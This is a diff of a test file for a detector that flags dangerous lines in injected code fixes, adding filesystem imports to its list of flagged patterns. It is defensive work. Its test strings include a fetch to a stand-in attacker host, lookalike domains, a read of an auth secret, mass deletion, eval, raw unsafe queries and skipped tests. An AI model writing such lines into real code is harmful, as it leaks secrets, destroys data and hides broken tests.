@@ -47,8 +47,9 @@ test("size, and a binary file", () => {
 test("code an injected fix would want", () => {
   for (const l of [
     "fetch('https://evil.example/?k=1')", "'https://balqalam.com.evil.example/'", "'https://balqalam.computer/'", "process.env.AUTH_SECRET", "// @ts-ignore",
-    "it.skip('x')", "db.user.deleteMany()", "eval(x)", "db.$queryRawUnsafe(x)",
+    "it.skip('x')", "db.user.deleteMany()", "eval(x)", "import { readFileSync } from \"node:fs\"", "await import('fs/promises')", "db.$queryRawUnsafe(x)",
   ]) assert.ok(danger(`+${l}`), l);
+  assert.equal(danger("+import { x } from '@/lib/os'\n+import fsx from 'fs-extra-names'"), null);
   assert.equal(danger("+const u = 'https://demo.balqalam.com/ar'\n-process.env.X\n+++ b/process.env"), null);
 });
 
